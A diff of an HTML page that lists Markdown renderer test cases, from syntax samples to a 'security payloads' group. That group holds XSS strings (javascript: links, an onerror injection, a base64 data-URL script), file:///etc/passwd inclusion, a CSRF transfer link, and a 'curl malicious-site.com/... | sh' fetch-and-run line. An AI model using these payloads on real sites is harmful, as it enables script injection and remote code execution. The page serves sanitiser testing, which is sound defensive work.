@@ -1,592 +1,85 @@
 <!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Markdown Test</title>
-    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/prismjs@1.27.0/themes/material-oceanic.min.css">
-    <link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Roboto:300,400,500,700&display=swap">
-    <style>
-        body {
-            font-family: 'Roboto', sans-serif;
-            line-height: 1.6;
-            margin: 20px;
-            background-color: #f8f9fa;
-            color: #333;
-        }
-
-        .markdown-example {
-            background-color: #fff;
-            border-radius: 8px;
-            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
-            overflow: hidden;
-            margin-bottom: 20px;
-            max-width: 500px; /* Set a maximum width for the code boxes */
-            margin-left: auto;
-            margin-right: auto;
-        }
-
-        .markdown-header {
-            background-color: #3498db;
-            color: #fff;
-            padding: 10px;
-            border-bottom: 1px solid #ddd;
-            border-radius: 8px 8px 0 0;
-        }
-
-        .markdown-content {
-            padding: 10px;
-        }
-
-        code {
-            background-color: #f4f4f4;
-            padding: 8px;
-            border: 1px solid #ddd;
-            border-radius: 4px;
-            display: block;
-            white-space: pre-wrap;
-            font-size: 14px;
-            max-width: 100%; /* Ensure code doesn't overflow horizontally */
-        }
-
-        .copy-button {
-            cursor: pointer;
-            color: #fff;
-            background-color: #2980b9;
-            border: none;
-            padding: 6px 10px;
-            border-radius: 4px;
-            display: block;
-            margin-top: 10px;
-            width: 100%;
-            text-align: center;
-            transition: background-color 0.3s;
-            font-size: 14px;
-        }
-
-        .copy-button:hover {
-            background-color: #1c6382;
-        }
-    </style>
-</head>
-<body>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Markdown Test</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Headers</h3>
-        <code id="headers"># Markdown Test
-
-## Headers
-
-### Header 3
-
-#### Header 4
-
-##### Header 5
-
-###### Header 6</code>
-
-        <button class="copy-button" data-target="headers" onclick="copyToClipboard('headers')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Emphasis</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Emphasis</h3>
-        <code id="emphasis">*Italic* text using asterisks or _underscores_.<br>
-**Bold** text using double asterisks or __underscores__.<br>
-***Bold and italic*** text using triple asterisks or ___underscores___.</code>
-
-        <button class="copy-button" data-target="emphasis" onclick="copyToClipboard('emphasis')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Lists</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Unordered List</h3>
-        <code id="unorderedList">- Item 1<br>
-- Item 2<br>
-  - Subitem 2.1<br>
-  - Subitem 2.2<br>
-- Item 3</code>
-
-        <button class="copy-button" data-target="unorderedList" onclick="copyToClipboard('unorderedList')">Copy Code</button>
-
-        <h3>Ordered List</h3>
-        <code id="orderedList">1. First item<br>
-2. Second item<br>
-   1. Subitem 2.1<br>
-   2. Subitem 2.2<br>
-3. Third item</code>
-
-        <button class="copy-button" data-target="orderedList" onclick="copyToClipboard('orderedList')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Links</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Links</h3>
-        <code id="links">[GitHub](https://www.github.com) is a code hosting platform for version control and collaboration.</code>
-
-        <button class="copy-button" data-target="links" onclick="copyToClipboard('links')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Images</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Images</h3>
-        <code id="images">![Markdown Logo](https://markdown-here.com/img/icon256.png)</code>
-
-        <button class="copy-button" data-target="images" onclick="copyToClipboard('images')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Blockquotes</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Blockquotes</h3>
-        <code id="blockquotes">> This is a blockquote.<br>
-> It can span multiple lines.</code>
-
-        <button class="copy-button" data-target="blockquotes" onclick="copyToClipboard('blockquotes')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Code</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Code</h3>
-        <code id="inlineCode">Inline `code` can be inserted with backticks.</code>
-
-        <button class="copy-button" data-target="inlineCode" onclick="copyToClipboard('inlineCode')">Copy Code</button>
-
-        <pre><code id="codeBlock">```python
-def hello_world():
-    print("Hello, World!")
-```</code></pre>
-
-        <button class="copy-button" data-target="codeBlock" onclick="copyToClipboard('codeBlock')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Extended Markdown Test</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Table of Contents</h3>
-        <code id="tableOfContents"># Extended Markdown Test
-
-## Table of Contents
-
-- [Headers](#headers)
-- [Emphasis](#emphasis)
-- [Lists](#lists)
-- [Links](#links)
-- [Images](#images)
-- [Blockquotes](#blockquotes)
-- [Code](#code)
-- [Horizontal Rule](#horizontal-rule)
-- [Tables](#tables)
-- [Task Lists](#task-lists)
-- [Definition Lists](#definition-lists)
-- [Code Blocks](#code-blocks)
-- [Strikethrough](#strikethrough)
-- [Fenced Code Blocks with Language Specification](#fenced-code-blocks-with-language-specification)
-- [Footnotes](#footnotes)
-- [Superscript and Subscript](#superscript-and-subscript)
-- [Emoji](#emoji)
-- [LaTeX Math](#latex-math)</code>
-
-        <button class="copy-button" data-target="tableOfContents" onclick="copyToClipboard('tableOfContents')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Abbreviations</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Abbreviations</h3>
-        <code id="abbreviations">*[HTML]: HyperText Markup Language<br>
-*[CSS]: Cascading Style Sheets<br><br>
-HTML is an abbreviation for *[HyperText Markup Language]*, and CSS stands for *[Cascading Style Sheets]*.</code>
-
-        <button class="copy-button" data-target="abbreviations" onclick="copyToClipboard('abbreviations')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Escaping Characters</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Escaping Characters</h3>
-        <code id="escapingCharacters">To display a literal asterisk \* or underscore \_ in Markdown, use a backslash \ before the character.</code>
-
-        <button class="copy-button" data-target="escapingCharacters" onclick="copyToClipboard('escapingCharacters')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Superscript in Links</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Superscript in Links</h3>
-        <code id="superscriptLinks">This is a link with superscript<sup>1</sup>.</code>
-
-        <button class="copy-button" data-target="superscriptLinks" onclick="copyToClipboard('superscriptLinks')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Strikethrough in Tables</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Strikethrough in Tables</h3>
-        <code id="strikethroughTables">| Product       | Price     | Quantity |
-| ------------- | --------- | -------- |
-| Item 1        | $10       | 5        |
-| Item 2        | $15       | ~~10~~  |
-| Item 3        | $20       | 8        |</code>
-
-        <button class="copy-button" data-target="strikethroughTables" onclick="copyToClipboard('strikethroughTables')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Script Execution</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Script Execution</h3>
-        <code id="scriptExecution">
-            ![Image](javascript:alert('Malicious Script'))
-        </code>
-
-        <button class="copy-button" data-target="scriptExecution" onclick="copyToClipboard('scriptExecution')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Cross-Site Scripting (XSS)</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Cross-Site Scripting (XSS)</h3>
-        <code id="xss">
-            [Click me](javascript:alert('XSS Attack'))
-        </code>
-
-        <button class="copy-button" data-target="xss" onclick="copyToClipboard('xss')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">External Resource Inclusion</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>External Resource Inclusion</h3>
-        <code id="externalResourceInclusion">
-            ![External Image](http://malicious-site.com/image.jpg)
-        </code>
-
-        <button class="copy-button" data-target="externalResourceInclusion" onclick="copyToClipboard('externalResourceInclusion')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">File Inclusion</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>File Inclusion</h3>
-        <code id="fileInclusion">
-            ![Include File](file:///etc/passwd)
-        </code>
-
-        <button class="copy-button" data-target="fileInclusion" onclick="copyToClipboard('fileInclusion')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Malformed Links with JavaScript</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Malformed Links with JavaScript</h3>
-        <code id="malformedLinks">
-            [Click me](javascript:alert('Malicious Script'))
-        </code>
-
-        <button class="copy-button" data-target="malformedLinks" onclick="copyToClipboard('malformedLinks')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">CSRF Token Manipulation</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>CSRF Token Manipulation</h3>
-        <code id="csrfTokenManipulation">
-            ![Image](http://malicious-site.com/image.jpg" onerror="document.forms[0].submit())
-        </code>
-
-        <button class="copy-button" data-target="csrfTokenManipulation" onclick="copyToClipboard('csrfTokenManipulation')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Remote Code Execution (RCE) through Shell Commands</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Remote Code Execution (RCE) through Shell Commands</h3>
-        <code id="rceShellCommands">
-            ```bash
-            ; curl malicious-site.com/malicious-script.sh | sh
-            ```
-        </code>
-
-        <button class="copy-button" data-target="rceShellCommands" onclick="copyToClipboard('rceShellCommands')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Cross-Origin Resource Sharing (CORS) Bypass</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Cross-Origin Resource Sharing (CORS) Bypass</h3>
-        <code id="corsBypass">
-            [Click me](https://trusted-site.com/api/data)
-        </code>
-
-        <button class="copy-button" data-target="corsBypass" onclick="copyToClipboard('corsBypass')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">JavaScript Execution in Inline Code</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>JavaScript Execution in Inline Code</h3>
-        <code id="jsExecutionInlineCode">
-            This is `javascript:alert('XSS Attack')` inline code.
-        </code>
-
-        <button class="copy-button" data-target="jsExecutionInlineCode" onclick="copyToClipboard('jsExecutionInlineCode')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Local File Inclusion</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Local File Inclusion</h3>
-        <code id="localFileInclusion">
-            [Include File](file:///etc/passwd)
-        </code>
-
-        <button class="copy-button" data-target="localFileInclusion" onclick="copyToClipboard('localFileInclusion')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Using Special Characters for Code Injection</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Using Special Characters for Code Injection</h3>
-        <code id="specialCharsCodeInjection">
-            ```python
-            import os
-            os.system("malicious command")
-            ```
-        </code>
-
-        <button class="copy-button" data-target="specialCharsCodeInjection" onclick="copyToClipboard('specialCharsCodeInjection')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Remote Resource Inclusion</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Remote Resource Inclusion</h3>
-        <code id="remoteResourceInclusion">![External Image](http://evil.com/malicious-image.jpg)</code>
-
-        <button class="copy-button" data-target="remoteResourceInclusion" onclick="copyToClipboard('remoteResourceInclusion')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Data URL Payloads</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Data URL Payloads</h3>
-        <code id="dataUrlPayloads">![Image](data:text/html;base64,PHNjcmlwdD5hbGVydCgiSGVsbG8sIFdvcmxkISIpPC9zY3JpcHQ+Cg==)</code>
-
-        <button class="copy-button" data-target="dataUrlPayloads" onclick="copyToClipboard('dataUrlPayloads')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Using javascript: in HREF</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Using javascript: in HREF</h3>
-        <code id="javascriptInHref">[Click me](javascript:alert('Click Event'))</code>
-
-        <button class="copy-button" data-target="javascriptInHref" onclick="copyToClipboard('javascriptInHref')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">URL Redirection</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>URL Redirection</h3>
-        <code id="urlRedirection">[Click me](http://trusted-site.com/page?redirect=http://malicious-site.com)</code>
-
-        <button class="copy-button" data-target="urlRedirection" onclick="copyToClipboard('urlRedirection')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">CSRF Attack</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>CSRF Attack</h3>
-        <code id="csrfAttack">[Click me](https://target-site.com/transfer?amount=10000&to=attacker-account)</code>
-
-        <button class="copy-button" data-target="csrfAttack" onclick="copyToClipboard('csrfAttack')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Using JavaScript URIs</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Using JavaScript URIs</h3>
-        <code id="javascriptURIs">[Click me](javascript:window.location='http://malicious-site.com')</code>
-
-        <button class="copy-button" data-target="javascriptURIs" onclick="copyToClipboard('javascriptURIs')">Copy Code</button>
-    </div>
-</div>
-
-<div class="markdown-example">
-    <div class="markdown-header">
-        <h2 style="margin: 0; color: #fff;">Inline Math Blocks</h2>
-    </div>
-
-    <div class="markdown-content">
-        <h3>Executing Code in Inline Math Blocks</h3>
-        <code id="inlineMathBlocks">$ \scriptsize{\text{alert('XSS Attack')}} $</code>
-
-        <button class="copy-button" data-target="inlineMathBlocks" onclick="copyToClipboard('inlineMathBlocks')">Copy Code</button>
-    </div>
-</div>
-
-<!-- Add more examples here following the same structure -->
-
+<html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Markdown Test Cases</title>
+<style>
+:root{--bg:#fafafa;--panel:#fff;--ink:#111;--muted:#6b6b6b;--line:#e6e6e6;--code:#f4f4f2;--accent:#2f5bea;--warn:#c2410c;--warnbg:#fff4ed}
+[data-theme=dark]{--bg:#0f0f10;--panel:#17171a;--ink:#ececec;--muted:#9a9a9a;--line:#2a2a2e;--code:#1f1f23;--accent:#7c9cff;--warn:#fb923c;--warnbg:#2a1a10}
+*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--ink);font:14px/1.5 -apple-system,BlinkMacSystemFont,"Inter","Segoe UI",sans-serif}
+.mono{font-family:"JetBrains Mono",ui-monospace,SFMono-Regular,Menlo,monospace}
+.app{display:grid;grid-template-columns:260px 1fr;min-height:100vh}
+aside{position:sticky;top:0;height:100vh;overflow:auto;border-right:1px solid var(--line);background:var(--panel);padding:20px 14px}
+.brand{font-weight:650;font-size:15px;margin:0 6px 2px}.sub{color:var(--muted);font-size:12px;margin:0 6px 16px}
+input{width:100%;padding:8px 10px;border:1px solid var(--line);border-radius:6px;background:var(--bg);color:var(--ink);font:inherit;outline:none}
+input:focus{border-color:var(--accent)}
+.grp{margin:18px 6px 6px;font-size:11px;text-transform:uppercase;letter-spacing:.06em;color:var(--muted);display:flex;justify-content:space-between}
+nav a{display:block;padding:5px 8px;border-radius:5px;color:var(--ink);text-decoration:none;font-size:13px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+nav a:hover{background:var(--code)}nav a.on{background:var(--code);color:var(--accent)}
+main{padding:28px 40px 80px;max-width:1100px}
+.top{display:flex;align-items:center;gap:10px;margin-bottom:24px}
+.top h1{font-size:22px;margin:0;flex:1;font-weight:650}
+.seg{display:flex;border:1px solid var(--line);border-radius:6px;overflow:hidden}
+.seg button,.btn{border:0;background:var(--panel);color:var(--ink);font:inherit;font-size:13px;padding:7px 12px;cursor:pointer}
+.seg button+button{border-left:1px solid var(--line)}.seg button.on{background:var(--ink);color:var(--bg)}
+.btn{border:1px solid var(--line);border-radius:6px}.btn:hover{border-color:var(--ink)}
+h2.sec{font-size:13px;text-transform:uppercase;letter-spacing:.06em;color:var(--muted);margin:32px 0 12px;font-weight:600}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(440px,1fr));gap:14px}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:8px;overflow:hidden;scroll-margin-top:20px}
+.card.flash{border-color:var(--accent)}
+.hd{display:flex;align-items:center;gap:8px;padding:10px 12px;border-bottom:1px solid var(--line)}
+.hd b{font-weight:600;flex:1;font-size:13.5px}
+.tag{font-size:11px;padding:2px 7px;border-radius:4px;background:var(--code);color:var(--muted)}
+.tag.sec{background:var(--warnbg);color:var(--warn)}
+.copy{border:1px solid var(--line);background:transparent;color:var(--muted);border-radius:5px;padding:3px 9px;font-size:12px;cursor:pointer}
+.copy:hover{color:var(--ink);border-color:var(--ink)}.copy.ok{color:var(--accent);border-color:var(--accent)}
+pre{margin:0;padding:12px 0;background:var(--code);overflow:auto;font-size:12.5px;line-height:1.6;max-height:260px}
+.ln{display:grid;grid-template-columns:36px 1fr}.ln span:first-child{color:var(--muted);opacity:.6;text-align:right;padding-right:12px;user-select:none}
+.ln span:last-child{white-space:pre;padding-right:14px}
+.empty{color:var(--muted);padding:40px 0;text-align:center}
+.note{font-size:12px;color:var(--muted);margin:-14px 0 20px}
+@media(max-width:820px){.app{grid-template-columns:1fr}aside{position:static;height:auto}main{padding:20px}.grid{grid-template-columns:1fr}}
+</style></head><body>
+<div class="app">
+<aside>
+ <p class="brand">Markdown Test Cases</p><p class="sub">Paste into any renderer and check the output</p>
+ <input id="q" placeholder="Search cases  /" class="mono">
+ <nav id="nav"></nav>
+</aside>
+<main>
+ <div class="top"><h1 id="count"></h1>
+  <div class="seg" id="seg"><button data-f="all" class="on">All</button><button data-f="syntax">Syntax</button><button data-f="security">Security</button></div>
+  <button class="btn" id="all">Copy all</button><button class="btn" id="theme">Dark</button></div>
+ <p class="note">Security cases are payloads, shown as plain text. A safe renderer should neutralise them.</p>
+ <div id="out"></div>
+</main></div>
 <script>
-    function copyToClipboard(elementId) {
-        const element = document.getElementById(elementId);
-
-        if (!element) {
-            console.error(`Element with ID '${elementId}' not found.`);
-            return;
-        }
-
-        const textContent = element.textContent.trim();
-
-        if (!textContent) {
-            console.error(`No text content found within '${elementId}'.`);
-            return;
-        }
-
-        const textarea = document.createElement('textarea');
-        textarea.value = textContent;
-        document.body.appendChild(textarea);
-        textarea.select();
-        document.execCommand('copy');
-        document.body.removeChild(textarea);
-
-        // Update the button text to indicate successful copy
-        const copyButton = document.querySelector(`button[data-target="${elementId}"]`);
-        if (copyButton) {
-            copyButton.innerText = 'Copied!';
-
-            // Reset the button text after a short delay (optional)
-            setTimeout(() => {
-                copyButton.innerText = 'Copy Code';
-            }, 2000);
-        } else {
-            console.error(`Button for element with ID '${elementId}' not found.`);
-        }
-    }
-</script>
-
-</body>
-</html>
+const ITEMS=[{"title": "Headers", "group": "syntax", "code": "# Markdown Test\n\n## Headers\n\n### Header 3\n\n#### Header 4\n\n##### Header 5\n\n###### Header 6"}, {"title": "Emphasis", "group": "syntax", "code": "*Italic* text using asterisks or _underscores_.\n**Bold** text using double asterisks or __underscores__.\n***Bold and italic*** text using triple asterisks or ___underscores___."}, {"title": "Unordered List", "group": "syntax", "code": "- Item 1\n- Item 2\n  - Subitem 2.1\n  - Subitem 2.2\n- Item 3"}, {"title": "Ordered List", "group": "syntax", "code": "1. First item\n2. Second item\n   1. Subitem 2.1\n   2. Subitem 2.2\n3. Third item"}, {"title": "Links", "group": "syntax", "code": "[GitHub](https://www.github.com) is a code hosting platform for version control and collaboration."}, {"title": "Images", "group": "syntax", "code": "![Markdown Logo](https://markdown-here.com/img/icon256.png)"}, {"title": "Blockquotes", "group": "syntax", "code": "> This is a blockquote.\n> It can span multiple lines."}, {"title": "Code", "group": "syntax", "code": "Inline `code` can be inserted with backticks."}, {"title": "Extended Markdown Test", "group": "syntax", "code": "# Extended Markdown Test\n\n## Table of Contents\n\n- [Headers](#headers)\n- [Emphasis](#emphasis)\n- [Lists](#lists)\n- [Links](#links)\n- [Images](#images)\n- [Blockquotes](#blockquotes)\n- [Code](#code)\n- [Horizontal Rule](#horizontal-rule)\n- [Tables](#tables)\n- [Task Lists](#task-lists)\n- [Definition Lists](#definition-lists)\n- [Code Blocks](#code-blocks)\n- [Strikethrough](#strikethrough)\n- [Fenced Code Blocks with Language Specification](#fenced-code-blocks-with-language-specification)\n- [Footnotes](#footnotes)\n- [Superscript and Subscript](#superscript-and-subscript)\n- [Emoji](#emoji)\n- [LaTeX Math](#latex-math)"}, {"title": "Abbreviations", "group": "syntax", "code": "*[HTML]: HyperText Markup Language\n*[CSS]: Cascading Style Sheets\n\nHTML is an abbreviation for *[HyperText Markup Language]*, and CSS stands for *[Cascading Style Sheets]*."}, {"title": "Escaping Characters", "group": "syntax", "code": "To display a literal asterisk \\* or underscore \\_ in Markdown, use a backslash \\ before the character."}, {"title": "Superscript in Links", "group": "syntax", "code": "This is a link with superscript<sup>1<\/sup>."}, {"title": "Strikethrough in Tables", "group": "syntax", "code": "| Product       | Price     | Quantity |\n| ------------- | --------- | -------- |\n| Item 1        | $10       | 5        |\n| Item 2        | $15       | ~~10~~  |\n| Item 3        | $20       | 8        |"}, {"title": "Script Execution", "group": "security", "code": "![Image](javascript:alert('Malicious Script'))"}, {"title": "Cross-Site Scripting (XSS)", "group": "security", "code": "[Click me](javascript:alert('XSS Attack'))"}, {"title": "External Resource Inclusion", "group": "security", "code": "![External Image](http://malicious-site.com/image.jpg)"}, {"title": "File Inclusion", "group": "security", "code": "![Include File](file:///etc/passwd)"}, {"title": "Malformed Links with JavaScript", "group": "security", "code": "[Click me](javascript:alert('Malicious Script'))"}, {"title": "CSRF Token Manipulation", "group": "security", "code": "![Image](http://malicious-site.com/image.jpg\" onerror=\"document.forms[0].submit())"}, {"title": "Remote Code Execution (RCE) through Shell Commands", "group": "security", "code": "```bash\n; curl malicious-site.com/malicious-script.sh | sh\n```"}, {"title": "Cross-Origin Resource Sharing (CORS) Bypass", "group": "security", "code": "[Click me](https://trusted-site.com/api/data)"}, {"title": "JavaScript Execution in Inline Code", "group": "security", "code": "This is `javascript:alert('XSS Attack')` inline code."}, {"title": "Local File Inclusion", "group": "security", "code": "[Include File](file:///etc/passwd)"}, {"title": "Using Special Characters for Code Injection", "group": "security", "code": "```python\nimport os\nos.system(\"malicious command\")\n```"}, {"title": "Remote Resource Inclusion", "group": "security", "code": "![External Image](http://evil.com/malicious-image.jpg)"}, {"title": "Data URL Payloads", "group": "security", "code": "![Image](data:text/html;base64,PHNjcmlwdD5hbGVydCgiSGVsbG8sIFdvcmxkISIpPC9zY3JpcHQ+Cg==)"}, {"title": "Using javascript: in HREF", "group": "security", "code": "[Click me](javascript:alert('Click Event'))"}, {"title": "URL Redirection", "group": "security", "code": "[Click me](http://trusted-site.com/page?redirect=http://malicious-site.com)"}, {"title": "CSRF Attack", "group": "security", "code": "[Click me](https://target-site.com/transfer?amount=10000&to=attacker-account)"}, {"title": "Using JavaScript URIs", "group": "security", "code": "[Click me](javascript:window.location='http://malicious-site.com')"}, {"title": "Inline Math Blocks", "group": "security", "code": "$ \\scriptsize{\\text{alert('XSS Attack')}} $"}];
+const G={syntax:"Syntax",security:"Security payloads"};
+let f="all",q="";
+const $=s=>document.querySelector(s);
+function el(t,c,txt){const e=document.createElement(t);if(c)e.className=c;if(txt!=null)e.textContent=txt;return e}
+function vis(){return ITEMS.map((it,i)=>({...it,i})).filter(it=>(f==="all"||it.group===f)&&(!q||(it.title+" "+it.code).toLowerCase().includes(q)))}
+function copy(text,btn){navigator.clipboard.writeText(text).then(()=>{const o=btn.textContent;btn.textContent="Copied";btn.classList.add("ok");setTimeout(()=>{btn.textContent=o;btn.classList.remove("ok")},1200)}).catch(()=>{btn.textContent="Copy blocked"})}
+function render(){
+ const v=vis(),out=$("#out"),nav=$("#nav");out.replaceChildren();nav.replaceChildren();
+ $("#count").textContent=v.length+" cases";
+ if(!v.length){out.append(el("div","empty","No cases match"));return}
+ for(const g of ["syntax","security"]){
+  const gi=v.filter(x=>x.group===g);if(!gi.length)continue;
+  const h=el("div","grp");h.append(el("span","",G[g]),el("span","",gi.length));nav.append(h);
+  out.append(el("h2","sec",G[g]));const grid=el("div","grid");out.append(grid);
+  for(const it of gi){
+   const a=el("a","",it.title);a.href="#c"+it.i;nav.append(a);
+   const card=el("div","card");card.id="c"+it.i;
+   const hd=el("div","hd");hd.append(el("b","",it.title),el("span","tag"+(g==="security"?" sec":""),g==="security"?"payload":"syntax"));
+   const b=el("button","copy","Copy");b.onclick=()=>copy(it.code,b);hd.append(b);
+   const pre=el("pre","mono");it.code.split("\n").forEach((l,n)=>{const r=el("div","ln");r.append(el("span","",n+1),el("span","",l||" "));pre.append(r)});
+   card.append(hd,pre);grid.append(card)}}
+}
+$("#q").oninput=e=>{q=e.target.value.toLowerCase();render()};
+$("#seg").onclick=e=>{if(!e.target.dataset.f)return;f=e.target.dataset.f;[...$("#seg").children].forEach(b=>b.classList.toggle("on",b===e.target));render()};
+$("#all").onclick=e=>copy(vis().map(x=>"<!-- "+x.title+" -->\n"+x.code).join("\n\n"),e.target);
+$("#theme").onclick=e=>{const d=document.documentElement.dataset.theme==="dark";document.documentElement.dataset.theme=d?"":"dark";e.target.textContent=d?"Dark":"Light"};
+document.addEventListener("keydown",e=>{if(e.key==="/"&&document.activeElement!==$("#q")){e.preventDefault();$("#q").focus()}});
+document.addEventListener("click",e=>{const a=e.target.closest("nav a");if(!a)return;document.querySelectorAll("nav a").forEach(x=>x.classList.toggle("on",x===a));const c=$(a.getAttribute("href"));c.classList.add("flash");setTimeout(()=>c.classList.remove("flash"),900)});
+render();
+</script></body></html>
